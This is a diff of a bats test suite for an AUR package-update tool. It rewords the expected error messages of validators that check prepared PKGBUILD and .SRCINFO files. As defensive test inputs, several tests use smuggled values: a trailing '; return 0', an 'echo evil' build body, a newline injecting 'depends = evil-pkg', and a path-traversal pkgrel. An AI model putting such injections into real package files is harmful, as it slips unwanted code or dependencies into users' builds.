-  [[ "$output" == *"AUR PKGBUILD has lines the update cannot rewrite"* ]]
+  [[ "$output" == *"AUR 'PKGBUILD' has lines the update cannot rewrite"* ]]
   [[ "$output" == *"11: pkgver=1.0.0 _note='"* ]]
 }
 
@@ -6611,7 +6611,7 @@ pkgver=1.1.0
 b2sums=('$H3' '$H4')"
   run check_prepared_pkgbuild "$OLD" "$NEW" 1.1.0
   [ "$status" -eq 1 ]
-  [[ "$output" == *"Prepared PKGBUILD changes the checksum arrays"* ]]
+  [[ "$output" == *"Prepared 'PKGBUILD' changes the checksum arrays"* ]]
 }
 
 @test "check_prepared_pkgbuild: rejects a new empty checksum array" {
@@ -6620,7 +6620,7 @@ b2sums=('$H3' '$H4')"
 sha256sums_aarch64=()"
   run check_prepared_pkgbuild "$OLD" "$NEW" 1.1.0
   [ "$status" -eq 1 ]
-  [[ "$output" == *"Prepared PKGBUILD changes the checksum arrays"* ]]
+  [[ "$output" == *"Prepared 'PKGBUILD' changes the checksum arrays"* ]]
 }
 
 # updpkgsums writes all checksum arrays in one block at the place of the
@@ -6713,13 +6713,13 @@ _sep=1
 b2sums=('$H3' '$H4')"
   run check_prepared_pkgbuild "$OLD" "$NEW" 1.1.0
   [ "$status" -eq 1 ]
-  [[ "$output" == *"Prepared PKGBUILD changes lines outside pkgver, pkgrel and checksums"* ]]
+  [[ "$output" == *"Prepared 'PKGBUILD' changes lines outside 'pkgver', 'pkgrel' and checksums"* ]]
   # The check takes checksum arrays among the leading assignments alone
   write_pkgbuild "$NEW" 1.1.0 1 "sha256sums=('$H3' '$H4')"
   printf "b2sums=('%s' '%s')\n" "$H3" "$H4" >>"$NEW"
   run check_prepared_pkgbuild "$OLD" "$NEW" 1.1.0
   [ "$status" -eq 1 ]
-  [[ "$output" == *"Prepared PKGBUILD has more than checksums, comments and line continuations in a checksum array, or a checksum array below a line that holds more than assignments and comments:"* ]]
+  [[ "$output" == *"Prepared 'PKGBUILD' has more than checksums, comments and line continuations in a checksum array, or a checksum array below a line that holds more than assignments and comments:"* ]]
 }
 
 @test "check_prepared_pkgbuild: rejects checksum arrays moved away from the place of the first one" {
@@ -6728,7 +6728,7 @@ b2sums=('$H3' '$H4')"
   sed -i -e '/^sha256sums=/d' -e "1i sha256sums=('$H3' '$H4')" "$NEW"
   run check_prepared_pkgbuild "$OLD" "$NEW" 1.1.0
   [ "$status" -eq 1 ]
-  [[ "$output" == *"Prepared PKGBUILD changes lines outside pkgver, pkgrel and checksums"* ]]
+  [[ "$output" == *"Prepared 'PKGBUILD' changes lines outside 'pkgver', 'pkgrel' and checksums"* ]]
 }
 
 # bash keeps the last of two arrays of one name
@@ -6739,7 +6739,7 @@ sha256sums=('$H1' '$H2')"
 sha256sums=('SKIP' '$H4')"
   run check_prepared_pkgbuild "$OLD" "$NEW" 1.1.0
   [ "$status" -eq 1 ]
-  [[ "$output" == *"Prepared PKGBUILD changes the checksum arrays"* ]]
+  [[ "$output" == *"Prepared 'PKGBUILD' changes the checksum arrays"* ]]
 }
 
 @test "check_prepared_pkgbuild: rejects a pkgver other than the expected version" {
@@ -6764,7 +6764,7 @@ sha256sums=('SKIP' '$H4')"
   sed -i 's|^url="https://example.com"$|url="https://example.com\x00"|' "$NEW"
   run check_prepared_pkgbuild "$OLD" "$NEW" 1.1.0
   [ "$status" -eq 1 ]
-  [[ "$output" == *"Prepared PKGBUILD holds a NUL byte"* ]]
+  [[ "$output" == *"Prepared 'PKGBUILD' holds a NUL byte"* ]]
 }
 
 @test "check_prepared_srcinfo: rejects a NUL byte" {
@@ -6773,7 +6773,7 @@ sha256sums=('SKIP' '$H4')"
   sed -i $'s/^\tlicense = MIT$/\tlicense = MIT\\x00 extra/' "$TEST_TMPDIR/new.SRCINFO"
   run check_prepared_srcinfo "" "$TEST_TMPDIR/old.SRCINFO" "$TEST_TMPDIR/new.SRCINFO" 1.1.0
   [ "$status" -eq 1 ]
-  [[ "$output" == *"Prepared .SRCINFO holds a NUL byte"* ]]
+  [[ "$output" == *"Prepared '.SRCINFO' holds a NUL byte"* ]]
 }
 
 @test "check_prepared_pkgbuild: rejects when a file cannot be read" {
@@ -6788,7 +6788,7 @@ sha256sums=('SKIP' '$H4')"
   write_pkgbuild "$NEW" 1.1.0 1 "sha256sums=('$H3' '$H4')"
   run check_prepared_pkgbuild "$OLD" "$NEW" 1.1.0
   [ "$status" -eq 1 ]
-  [[ "$output" == *"AUR PKGBUILD has more than checksums, comments and line continuations in a checksum array"* ]]
+  [[ "$output" == *"AUR 'PKGBUILD' has more than checksums, comments and line continuations in a checksum array"* ]]
   [[ "$output" == *"; return 0"* ]]
 }
 
@@ -6800,7 +6800,7 @@ sha256sums=('SKIP' '$H4')"
   printf '%s\n' 'build() {' '  echo safe' 'sha256sums_x86_64=()' '  echo evil' '}' >>"$NEW"
   run check_prepared_pkgbuild "$OLD" "$NEW" 1.1.0
   [ "$status" -eq 1 ]
-  [[ "$output" == *"AUR PKGBUILD has"*"or a checksum array below a line that holds more than assignments and comments:"* ]]
+  [[ "$output" == *"AUR 'PKGBUILD' has"*"or a checksum array below a line that holds more than assignments and comments:"* ]]
   [[ "$output" == *"sha256sums_x86_64=() ; return 0"* ]]
 }
 
@@ -6813,7 +6813,7 @@ sha256sums=('SKIP' '$H4')"
   printf '%s\n' "$doc" >>"$NEW"
   run check_prepared_pkgbuild "$OLD" "$NEW" 1.1.0
   [ "$status" -eq 1 ]
-  [[ "$output" == *"AUR PKGBUILD has"* ]]
+  [[ "$output" == *"AUR 'PKGBUILD' has"* ]]
 }
 
 @test "check_prepared_pkgbuild: rejects a checksum array in a string" {
@@ -6827,7 +6827,7 @@ sha256sums=('SKIP')
 sha256sums=('$H3' '$H4')"
   run check_prepared_pkgbuild "$OLD" "$NEW" 1.1.0
   [ "$status" -eq 1 ]
-  [[ "$output" == *"AUR PKGBUILD has"* ]]
+  [[ "$output" == *"AUR 'PKGBUILD' has"* ]]
 }
 
 # Quotes, a # or a parenthesis can keep $(...) open past its first ), and aliases rewrite the
@@ -6844,7 +6844,7 @@ sha256sums=('$H1' '$H2')"
     write_pkgbuild "$NEW" 1.1.0 1 "$lead
 sha256sums=('$H3' '$H4')"
     run check_prepared_pkgbuild "$OLD" "$NEW" 1.1.0
-    [ "$status" -eq 1 ] && [[ "$output" == *"AUR PKGBUILD has"* ]] || {
+    [ "$status" -eq 1 ] && [[ "$output" == *"AUR 'PKGBUILD' has"* ]] || {
       echo "taken: $lead"
       echo "$output"
       return 1
@@ -6933,7 +6933,7 @@ EOF
   sed -i $'s/^\tlicense = MIT$/\tlicense = MIT\r/' "$TEST_TMPDIR/new.SRCINFO"
   run check_prepared_srcinfo "" "$TEST_TMPDIR/old.SRCINFO" "$TEST_TMPDIR/new.SRCINFO" 1.1.0
   [ "$status" -eq 1 ]
-  [[ "$output" == *"does not follow the version as the PKGBUILD does: \$'license = MIT\\r', expected license = MIT" ]]
+  [[ "$output" == *"does not follow the version as the 'PKGBUILD' does: \$'license = MIT\\r', expected license = MIT" ]]
 }
 
 # Packages with arch=(any) build on each arch of pkgbase, from the sources of that arch
@@ -7093,13 +7093,13 @@ EOF
     '' 'pkgname = foo' >"$TEST_TMPDIR/new.SRCINFO"
   run check_prepared_srcinfo "" "$TEST_TMPDIR/old.SRCINFO" "$TEST_TMPDIR/new.SRCINFO" 1.3
   [ "$status" -eq 1 ]
-  [[ "$output" == *"The AUR .SRCINFO has pkgrel = 3/../../other, which makepkg does not write"* ]]
+  [[ "$output" == *"The AUR '.SRCINFO' has pkgrel = 3/../../other, which 'makepkg' does not write"* ]]
   local rel
   for rel in x3 3x4 1.2.3 .5 1.; do
     sed -i "s|^\tpkgrel = .*|\tpkgrel = $rel|" "$TEST_TMPDIR/old.SRCINFO"
     run check_prepared_srcinfo "" "$TEST_TMPDIR/old.SRCINFO" "$TEST_TMPDIR/new.SRCINFO" 1.3
     [ "$status" -eq 1 ]
-    [[ "$output" == *"The AUR .SRCINFO has pkgrel = $rel, which makepkg does not write"* ]]
+    [[ "$output" == *"The AUR '.SRCINFO' has pkgrel = $rel, which 'makepkg' does not write"* ]]
   done
 }
 
@@ -7121,7 +7121,7 @@ EOF
     arch_srcinfo "$TEST_TMPDIR/new.SRCINFO" 2.4.0 "$H3" "${pkgbase[i]}" "${after[i]}"
     run check_prepared_srcinfo "" "$TEST_TMPDIR/old.SRCINFO" "$TEST_TMPDIR/new.SRCINFO" 2.4.0
     [ "$status" -eq 1 ]
-    [[ "$output" == *"Prepared .SRCINFO changes no source URL and no checksum for aarch64, so the new version would hold the files of the old one"* ]]
+    [[ "$output" == *"Prepared '.SRCINFO' changes no source URL and no checksum for aarch64, so the new version would hold the files of the old one"* ]]
   done
 }
 
@@ -7140,7 +7140,7 @@ EOF
   groups_srcinfo "$TEST_TMPDIR/new.SRCINFO" 2.0 "$H3" "$H3" "$H2"
   run check_prepared_srcinfo "" "$TEST_TMPDIR/old.SRCINFO" "$TEST_TMPDIR/new.SRCINFO" 2.0
   [ "$status" -eq 1 ]
-  [[ "$output" == *"Prepared .SRCINFO changes no source URL and no checksum for aarch64, so the new version would hold the files of the old one"* ]]
+  [[ "$output" == *"Prepared '.SRCINFO' changes no source URL and no checksum for aarch64, so the new version would hold the files of the old one"* ]]
 
   groups_srcinfo "$TEST_TMPDIR/new.SRCINFO" 2.0 "$H3" "$H3" "$H4"
   run check_prepared_srcinfo "" "$TEST_TMPDIR/old.SRCINFO" "$TEST_TMPDIR/new.SRCINFO" 2.0
@@ -7179,7 +7179,7 @@ EOF
   patch_srcinfo "$TEST_TMPDIR/new.SRCINFO" 2.0 latest "$H1"
   run check_prepared_srcinfo "" "$TEST_TMPDIR/old.SRCINFO" "$TEST_TMPDIR/new.SRCINFO" 2.0
   [ "$status" -eq 1 ]
-  [[ "$output" == *"Prepared .SRCINFO changes no source URL and no checksum for "* ]]
+  [[ "$output" == *"Prepared '.SRCINFO' changes no source URL and no checksum for "* ]]
 }
 
 # makepkg writes the arch lines of a package function as the function sets them, whatever
@@ -7205,7 +7205,7 @@ EOF
   fn_srcinfo "$TEST_TMPDIR/new.SRCINFO" 2.0 "$H3" "$both" ''
   run check_prepared_srcinfo "" "$TEST_TMPDIR/old.SRCINFO" "$TEST_TMPDIR/new.SRCINFO" 2.0 "" "" 1 "" "" aarch64 ""
   [ "$status" -eq 1 ]
-  [[ "$output" == *"Prepared .SRCINFO adds or removes lines"* ]]
+  [[ "$output" == *"Prepared '.SRCINFO' adds or removes lines"* ]]
   # Arches that come back have the lines of the function in both copies
   fn_srcinfo "$TEST_TMPDIR/old.SRCINFO" 1.0 "$H1" $'\tarch = x86_64' "$both"
   fn_srcinfo "$TEST_TMPDIR/new.SRCINFO" 2.0 "$H3" "$both" "$both"
@@ -7346,7 +7346,7 @@ write_srcinfo_lookalike() {
   write_srcinfo_line "$TEST_TMPDIR/new.SRCINFO" 2.1 "depends = glibc>=2.9"
   run check_prepared_srcinfo "depends=('glibc>=2.0.1')" "$TEST_TMPDIR/old.SRCINFO" "$TEST_TMPDIR/new.SRCINFO" 2.1
   [ "$status" -eq 1 ]
-  [[ "$output" == *"changes a value the PKGBUILD holds as text: depends = glibc>=2.9, expected depends = glibc>=2.0.1"* ]]
+  [[ "$output" == *"changes a value the 'PKGBUILD' holds as text: depends = glibc>=2.9, expected depends = glibc>=2.0.1"* ]]
 }
 
 @test "check_prepared_srcinfo: keeps a line the PKGBUILD holds as text" {
@@ -7357,7 +7357,7 @@ write_srcinfo_lookalike() {
   write_srcinfo_line "$TEST_TMPDIR/new.SRCINFO" 2.1.0 "license = Apache-2.1"
   run check_prepared_srcinfo "license=('Apache-2.0')" "$TEST_TMPDIR/old.SRCINFO" "$TEST_TMPDIR/new.SRCINFO" 2.1.0
   [ "$status" -eq 1 ]
-  [[ "$output" == *"Prepared .SRCINFO line 4 changes a value the PKGBUILD holds as text: license = Apache-2.1, expected license = Apache-2.0"* ]]
+  [[ "$output" == *"Prepared '.SRCINFO' line 4 changes a value the 'PKGBUILD' holds as text: license = Apache-2.1, expected license = Apache-2.0"* ]]
 }
 
 @test "check_prepared_srcinfo: a line the PKGBUILD derives follows the version" {
@@ -7370,7 +7370,7 @@ write_srcinfo_lookalike() {
   write_srcinfo_line "$TEST_TMPDIR/new.SRCINFO" 2.1 "provides = tool=2.0"
   run check_prepared_srcinfo "$text" "$TEST_TMPDIR/old.SRCINFO" "$TEST_TMPDIR/new.SRCINFO" 2.1
   [ "$status" -eq 1 ]
-  [[ "$output" == *"Prepared .SRCINFO line 4 does not follow the version as the PKGBUILD does: provides = tool=2.0, expected provides = tool=2.1"* ]]
+  [[ "$output" == *"Prepared '.SRCINFO' line 4 does not follow the version as the 'PKGBUILD' does: provides = tool=2.0, expected provides = tool=2.1"* ]]
 }
 
 @test "check_prepared_srcinfo: a commented out line does not make a derived line literal" {
@@ -7380,7 +7380,7 @@ write_srcinfo_lookalike() {
   write_srcinfo_line "$TEST_TMPDIR/new.SRCINFO" 2.1 "provides = tool=2.0"
   run check_prepared_srcinfo "$(_pkgbuild_text "$OLD")" "$TEST_TMPDIR/old.SRCINFO" "$TEST_TMPDIR/new.SRCINFO" 2.1
   [ "$status" -eq 1 ]
-  [[ "$output" == *"does not follow the version as the PKGBUILD does"* ]]
+  [[ "$output" == *"does not follow the version as the 'PKGBUILD' does"* ]]
 }
 
 @test "check_prepared_srcinfo: a line of a split package follows the version" {
@@ -7390,7 +7390,7 @@ write_srcinfo_lookalike() {
   sed -i 's/^\tdepends = demo=1.1.0$/\tdepends = demo=1.0.0/' "$TEST_TMPDIR/new.SRCINFO"
   run check_prepared_srcinfo "$(_pkgbuild_text "$OLD")" "$TEST_TMPDIR/old.SRCINFO" "$TEST_TMPDIR/new.SRCINFO" 1.1.0
   [ "$status" -eq 1 ]
-  [[ "$output" == *"line 15 does not follow the version as the PKGBUILD does: depends = demo=1.0.0, expected depends = demo=1.1.0"* ]]
+  [[ "$output" == *"line 15 does not follow the version as the 'PKGBUILD' does: depends = demo=1.0.0, expected depends = demo=1.1.0"* ]]
 }
 
 @test "check_prepared_srcinfo: a pkgdesc from a major version derived from pkgver follows it" {
@@ -7427,7 +7427,7 @@ write_srcinfo_sources() {
   write_srcinfo_sources "$TEST_TMPDIR/new.SRCINFO" 2026.09.10 "$src" "$H1"
   run check_prepared_srcinfo "" "$TEST_TMPDIR/old.SRCINFO" "$TEST_TMPDIR/new.SRCINFO" 2026.09.10
   [ "$status" -eq 1 ]
-  [[ "$output" == *"Prepared .SRCINFO changes no source URL and no checksum"* ]]
+  [[ "$output" == *"Prepared '.SRCINFO' changes no source URL and no checksum"* ]]
 }
 
 @test "check_prepared_srcinfo: rejects a source without the version that keeps its checksum" {
@@ -7436,7 +7436,7 @@ write_srcinfo_sources() {
   write_srcinfo_sources "$TEST_TMPDIR/new.SRCINFO" 6.00.3092 "$src" "$H1"
   run check_prepared_srcinfo "" "$TEST_TMPDIR/old.SRCINFO" "$TEST_TMPDIR/new.SRCINFO" 6.00.3092
   [ "$status" -eq 1 ]
-  [[ "$output" == *"Prepared .SRCINFO changes no source URL and no checksum"* ]]
+  [[ "$output" == *"Prepared '.SRCINFO' changes no source URL and no checksum"* ]]
 }
 
 # pamac-aur saves the archive of a commit as pamac-$pkgver-$pkgrel.zip
@@ -7445,7 +7445,7 @@ write_srcinfo_sources() {
   write_srcinfo_sources "$TEST_TMPDIR/new.SRCINFO" 1.1.0 "demo-1.1.0.zip::https://example.com/archive/363e794.zip" "$H1"
   run check_prepared_srcinfo "" "$TEST_TMPDIR/old.SRCINFO" "$TEST_TMPDIR/new.SRCINFO" 1.1.0
   [ "$status" -eq 1 ]
-  [[ "$output" == *"Prepared .SRCINFO changes no source URL and no checksum"* ]]
+  [[ "$output" == *"Prepared '.SRCINFO' changes no source URL and no checksum"* ]]
 }
 
 @test "check_prepared_srcinfo: accepts a bump that changes the name and the URL of a download" {
@@ -7503,7 +7503,7 @@ write_srcinfo_sources() {
   write_srcinfo_sources "$TEST_TMPDIR/new.SRCINFO" 1.12.0 "$src" SKIP
   run check_prepared_srcinfo "" "$TEST_TMPDIR/old.SRCINFO" "$TEST_TMPDIR/new.SRCINFO" 1.12.0
   [ "$status" -eq 1 ]
-  [[ "$output" == *"Prepared .SRCINFO changes no source URL and no checksum"* ]]
+  [[ "$output" == *"Prepared '.SRCINFO' changes no source URL and no checksum"* ]]
 }
 
 @test "check_prepared_srcinfo: rejects a bump that keeps any VCS pin" {
@@ -7522,7 +7522,7 @@ write_srcinfo_sources() {
         echo "accepted: $src $sum"
         return 1
       }
-      [[ "$output" == *"Prepared .SRCINFO changes no source URL and no checksum"* ]]
+      [[ "$output" == *"Prepared '.SRCINFO' changes no source URL and no checksum"* ]]
     done
   done
 }
@@ -7564,7 +7564,7 @@ write_srcinfo_sources() {
     "player.desktop::https://example.com/raw/v1.5.0/player.desktop" "$H3"
   run check_prepared_srcinfo "" "$TEST_TMPDIR/old.SRCINFO" "$TEST_TMPDIR/new.SRCINFO" 1.5.0
   [ "$status" -eq 1 ]
-  [[ "$output" == *"Prepared .SRCINFO line 4 saves the download of the old version under a new name: player-1.5.0.zip::https://example.com/archive/0123abc.zip"* ]]
+  [[ "$output" == *"Prepared '.SRCINFO' line 4 saves the download of the old version under a new name: player-1.5.0.zip::https://example.com/archive/0123abc.zip"* ]]
 }
 
 @test "check_prepared_srcinfo: accepts a renamed download with a new checksum" {
@@ -7654,7 +7654,7 @@ write_srcinfo_archs() {
     x86_64 "https://example.com/dl/v2.4.0/tool-2.4.0-x86_64.tar.gz" "$H3" aarch64 "$arm" "$H2"
   run check_prepared_srcinfo "" "$TEST_TMPDIR/old.SRCINFO" "$TEST_TMPDIR/new.SRCINFO" 2.4.0
   [ "$status" -eq 1 ]
-  [[ "$output" == *"Prepared .SRCINFO changes no source URL and no checksum for aarch64, so the new version would hold the files of the old one"* ]]
+  [[ "$output" == *"Prepared '.SRCINFO' changes no source URL and no checksum for aarch64, so the new version would hold the files of the old one"* ]]
 }
 
 # Architectures without sources of their own build from the common ones
@@ -7666,7 +7666,7 @@ write_srcinfo_archs() {
     x86_64 "https://example.com/dl/v2.4.0/tool-2.4.0-x86_64.tar.gz" "$H3" aarch64 "" ""
   run check_prepared_srcinfo "" "$TEST_TMPDIR/old.SRCINFO" "$TEST_TMPDIR/new.SRCINFO" 2.4.0
   [ "$status" -eq 1 ]
-  [[ "$output" == *"Prepared .SRCINFO changes no source URL and no checksum for aarch64"* ]]
+  [[ "$output" == *"Prepared '.SRCINFO' changes no source URL and no checksum for aarch64"* ]]
 }
 
 # The common sources count for every architecture
@@ -7690,7 +7690,7 @@ write_srcinfo_archs() {
     x86_64 "https://example.com/v2.0/tool-x86_64.tar.gz" "$H3" aarch64 "https://example.com/v2.0/tool-aarch64.tar.gz" "$H4"
   run check_prepared_srcinfo "" "$TEST_TMPDIR/old.SRCINFO" "$TEST_TMPDIR/new.SRCINFO" 2.0
   [ "$status" -eq 1 ]
-  [[ "$output" == *"Prepared .SRCINFO changes no common source URL and no common checksum beside a VCS pin, so the new version would hold the files of the old one"* ]]
+  [[ "$output" == *"Prepared '.SRCINFO' changes no common source URL and no common checksum beside a VCS pin, so the new version would hold the files of the old one"* ]]
   # Patches of the version in the sources of one arch move no common source either
   write_srcinfo_archs "$TEST_TMPDIR/old.SRCINFO" 1.0 "$pin" SKIP aarch64 "https://example.com/v1.0/arm.patch" SKIP
   write_srcinfo_archs "$TEST_TMPDIR/new.SRCINFO" 2.0 "$pin" SKIP aarch64 "https://example.com/v2.0/arm.patch" SKIP
@@ -7731,7 +7731,7 @@ write_srcinfo_archs() {
   [ "$status" -eq 0 ]
   run check_prepared_srcinfo "" "$TEST_TMPDIR/old.SRCINFO" "$TEST_TMPDIR/new.SRCINFO" 1.0.0.beta.24
   [ "$status" -eq 1 ]
-  [[ "$output" == *"Prepared .SRCINFO line 4 is not the AUR source with the new version"* ]]
+  [[ "$output" == *"Prepared '.SRCINFO' line 4 is not the AUR source with the new version"* ]]
 }
 
 # nodejs-inshellisense: pkgver 0.0.1_rc.20 with pkgver_dash _, ${pkgver//_/-}
@@ -7754,7 +7754,7 @@ write_srcinfo_archs() {
   [ "$status" -eq 0 ]
   run check_prepared_srcinfo "" "$TEST_TMPDIR/old.SRCINFO" "$TEST_TMPDIR/new.SRCINFO" 2.5.0
   [ "$status" -eq 1 ]
-  [[ "$output" == *"Prepared .SRCINFO line 4 is not the AUR source with the new version"* ]]
+  [[ "$output" == *"Prepared '.SRCINFO' line 4 is not the AUR source with the new version"* ]]
 }
 
 @test "check_prepared_srcinfo: rejects a dash dropped before the version with pkgver_dash ''" {
@@ -7762,7 +7762,7 @@ write_srcinfo_archs() {
   write_srcinfo_sources "$TEST_TMPDIR/new.SRCINFO" 2.5.0rc2 "https://example.com/demo2.5.0-rc2.tgz" "$H2"
   run check_prepared_srcinfo "" "$TEST_TMPDIR/old.SRCINFO" "$TEST_TMPDIR/new.SRCINFO" 2.5.0rc2 drop
   [ "$status" -eq 1 ]
-  [[ "$output" == *"Prepared .SRCINFO line 4 is not the AUR source with the new version"* ]]
+  [[ "$output" == *"Prepared '.SRCINFO' line 4 is not the AUR source with the new version"* ]]
 }
 
 @test "check_prepared_srcinfo: rejects a dash outside the version with pkgver_dash ''" {
@@ -7770,7 +7770,7 @@ write_srcinfo_archs() {
   write_srcinfo_sources "$TEST_TMPDIR/new.SRCINFO" 2.5.0rc2 "https://example-com/demo-2.5.0-rc2.tgz" "$H2"
   run check_prepared_srcinfo "" "$TEST_TMPDIR/old.SRCINFO" "$TEST_TMPDIR/new.SRCINFO" 2.5.0rc2 drop
   [ "$status" -eq 1 ]
-  [[ "$output" == *"Prepared .SRCINFO line 4 is not the AUR source with the new version"* ]]
+  [[ "$output" == *"Prepared '.SRCINFO' line 4 is not the AUR source with the new version"* ]]
 }
 
 @test "check_prepared_srcinfo: rejects another character in place of a dot with pkgver_dash" {
@@ -7778,7 +7778,7 @@ write_srcinfo_archs() {
   write_srcinfo_sources "$TEST_TMPDIR/new.SRCINFO" 0.0.4 "https://example.com/0x0x4/demo.tgz" "$H2"
   run check_prepared_srcinfo "" "$TEST_TMPDIR/old.SRCINFO" "$TEST_TMPDIR/new.SRCINFO" 0.0.4 _
   [ "$status" -eq 1 ]
-  [[ "$output" == *"Prepared .SRCINFO line 4 is not the AUR source with the new version"* ]]
+  [[ "$output" == *"Prepared '.SRCINFO' line 4 is not the AUR source with the new version"* ]]
 }
 
 # Empty patterns match the empty string at every pass
@@ -7793,7 +7793,7 @@ write_srcinfo_archs() {
   write_srcinfo_sources "$TEST_TMPDIR/new.SRCINFO" 1.0.0.beta.24 "https://static-crates.io/pijul-1.0.0-beta.24.crate" "$H2"
   run check_prepared_srcinfo "" "$TEST_TMPDIR/old.SRCINFO" "$TEST_TMPDIR/new.SRCINFO" 1.0.0.beta.24 .
   [ "$status" -eq 1 ]
-  [[ "$output" == *"Prepared .SRCINFO line 4 is not the AUR source with the new version"* ]]
+  [[ "$output" == *"Prepared '.SRCINFO' line 4 is not the AUR source with the new version"* ]]
 }
 
 # pkgver 4.4215 for build 4215 with pkgver_format '4.%s', and the build in
@@ -7806,7 +7806,7 @@ write_srcinfo_archs() {
   [ "$status" -eq 0 ]
   run check_prepared_srcinfo "" "$TEST_TMPDIR/old.SRCINFO" "$TEST_TMPDIR/new.SRCINFO" 4.4216
   [ "$status" -eq 1 ]
-  [[ "$output" == *"Prepared .SRCINFO line 4 is not the AUR source with the new version"* ]]
+  [[ "$output" == *"Prepared '.SRCINFO' line 4 is not the AUR source with the new version"* ]]
 }
 
 @test "check_prepared_srcinfo: rejects another number in place of the upstream version" {
@@ -7815,7 +7815,7 @@ write_srcinfo_archs() {
   write_srcinfo_sources "$TEST_TMPDIR/new.SRCINFO" 4.4216 "${url}_4217_x64.tar.xz" "$H2"
   run check_prepared_srcinfo "" "$TEST_TMPDIR/old.SRCINFO" "$TEST_TMPDIR/new.SRCINFO" 4.4216 "" '4.%s'
   [ "$status" -eq 1 ]
-  [[ "$output" == *"Prepared .SRCINFO line 4 is not the AUR source with the new version"* ]]
+  [[ "$output" == *"Prepared '.SRCINFO' line 4 is not the AUR source with the new version"* ]]
 }
 
 @test "_unformat_version: prints the version inside the format" {
@@ -7879,7 +7879,7 @@ write_srcinfo_archs() {
       echo "taken: ${ver@Q}"
       return 1
     }
-    [[ "$output" == *"The AUR .SRCINFO has pkgver = "* ]]
+    [[ "$output" == *"The AUR '.SRCINFO' has pkgver = "* ]]
   done
 }
 
@@ -7888,7 +7888,7 @@ write_srcinfo_archs() {
   write_srcinfo "$TEST_TMPDIR/new.SRCINFO" 1.1.0 1 "$H3" "$H4"
   run timeout 20 bash -c 'source "$1/scripts/lib.sh"; check_prepared_srcinfo "" "$1/old.SRCINFO" "$1/new.SRCINFO" 1.1.0' _ "$TEST_TMPDIR"
   [ "$status" -eq 1 ]
-  [[ "$output" == *"The AUR .SRCINFO has pkgver = +1, which aurtomator does not take"* ]]
+  [[ "$output" == *"The AUR '.SRCINFO' has pkgver = +1, which aurtomator does not take"* ]]
 }
 
 @test "check_arches_back: refuses an AUR pkgver that starts with +" {
@@ -7899,7 +7899,7 @@ write_srcinfo_archs() {
   write_srcinfo "$TEST_TMPDIR/prepared/.SRCINFO" 1.1.0 1 "$H3" "$H4"
   run timeout 20 bash -c 'source "$1/scripts/lib.sh"; check_arches_back "$1/arches" "$1/prepared" aarch64 1.1.0' _ "$TEST_TMPDIR"
   [ "$status" -eq 1 ]
-  [[ "$output" == *"The AUR .SRCINFO has pkgver = +1, which aurtomator does not take"* ]]
+  [[ "$output" == *"The AUR '.SRCINFO' has pkgver = +1, which aurtomator does not take"* ]]
 }
 
 @test "check_arches_back: keeps the digits of an arch name that holds the old version" {
@@ -8055,7 +8055,7 @@ write_srcinfo_arch() {
   sed -i $'s/^\tlicense = MIT$/\tlicense = MIT\\n\tdepends = evil-pkg/' "$TEST_TMPDIR/new.SRCINFO"
   run check_prepared_srcinfo "" "$TEST_TMPDIR/old.SRCINFO" "$TEST_TMPDIR/new.SRCINFO" 1.1.0
   [ "$status" -eq 1 ]
-  [[ "$output" == *"Prepared .SRCINFO adds or removes lines"* ]]
+  [[ "$output" == *"Prepared '.SRCINFO' adds or removes lines"* ]]
 }
 
 # haskell-haxml: an older makepkg ended .SRCINFO with a blank line
@@ -8081,7 +8081,7 @@ write_srcinfo_arch() {
   sed -i $'s/^\tlicense = MIT$/\tlicense = MIT\\n/' "$TEST_TMPDIR/new.SRCINFO"
   run check_prepared_srcinfo "" "$TEST_TMPDIR/old.SRCINFO" "$TEST_TMPDIR/new.SRCINFO" 1.1.0
   [ "$status" -eq 1 ]
-  [[ "$output" == *"Prepared .SRCINFO adds or removes lines"* ]]
+  [[ "$output" == *"Prepared '.SRCINFO' adds or removes lines"* ]]
 }
 
 @test "check_prepared_srcinfo: rejects a line with another key than the AUR copy" {
@@ -8090,7 +8090,7 @@ write_srcinfo_arch() {
   sed -i $'s/^\tsha256sums = '"$H4"'$/\tb2sums = '"$H4"'/' "$TEST_TMPDIR/new.SRCINFO"
   run check_prepared_srcinfo "" "$TEST_TMPDIR/old.SRCINFO" "$TEST_TMPDIR/new.SRCINFO" 1.1.0
   [ "$status" -eq 1 ]
-  [[ "$output" == *"Prepared .SRCINFO line 11 has another key than the AUR copy: b2sums = $H4"* ]]
+  [[ "$output" == *"Prepared '.SRCINFO' line 11 has another key than the AUR copy: b2sums = $H4"* ]]
 }
 
 # A .SRCINFO without pkgver gives no old version, and the empty string
@@ -8107,7 +8107,7 @@ write_srcinfo_arch() {
   sed -i $'s/^\tlicense = MIT$/\tlicensesums = abc/' "$TEST_TMPDIR/new.SRCINFO"
   run check_prepared_srcinfo "license=('MIT')" "$TEST_TMPDIR/old.SRCINFO" "$TEST_TMPDIR/new.SRCINFO" 1.1.0
   [ "$status" -eq 1 ]
-  [[ "$output" == *"line 7 changes a value the PKGBUILD holds as text: licensesums = abc, expected license = MIT"* ]]
+  [[ "$output" == *"line 7 changes a value the 'PKGBUILD' holds as text: licensesums = abc, expected license = MIT"* ]]
 }
 
 @test "check_prepared_srcinfo: rejects a source change beyond the version" {
@@ -8138,7 +8138,7 @@ write_srcinfo_arch() {
   write_srcinfo "$TEST_TMPDIR/new.SRCINFO" 1.2.0 1 "$H3" "$H4"
   run check_prepared_srcinfo "" "$TEST_TMPDIR/old.SRCINFO" "$TEST_TMPDIR/new.SRCINFO" 1.1.0
   [ "$status" -eq 1 ]
-  [[ "$output" == *"Prepared .SRCINFO has pkgver = 1.2.0, expected 1.1.0"* ]]
+  [[ "$output" == *"Prepared '.SRCINFO' has pkgver = 1.2.0, expected 1.1.0"* ]]
 }
 
 @test "check_prepared_srcinfo: rejects a pkgrel other than 1" {
@@ -8146,7 +8146,7 @@ write_srcinfo_arch() {
   write_srcinfo "$TEST_TMPDIR/new.SRCINFO" 1.1.0 2 "$H3" "$H4"
   run check_prepared_srcinfo "" "$TEST_TMPDIR/old.SRCINFO" "$TEST_TMPDIR/new.SRCINFO" 1.1.0
   [ "$status" -eq 1 ]
-  [[ "$output" == *"Prepared .SRCINFO has pkgrel = 2, expected 1"* ]]
+  [[ "$output" == *"Prepared '.SRCINFO' has pkgrel = 2, expected 1"* ]]
 }
 
 @test "check_prepared_files: refuses a PKGBUILD of the AUR repo that is a symlink" {
@@ -8174,7 +8174,7 @@ write_srcinfo_arch() {
   write_srcinfo "$TEST_TMPDIR/prepared/.SRCINFO" 1.1.0 1 "$H3" "$H4"
   LC_ALL=C.UTF-8 run check_prepared_files "$TEST_TMPDIR/aur" "$TEST_TMPDIR/prepared" 1.1.0
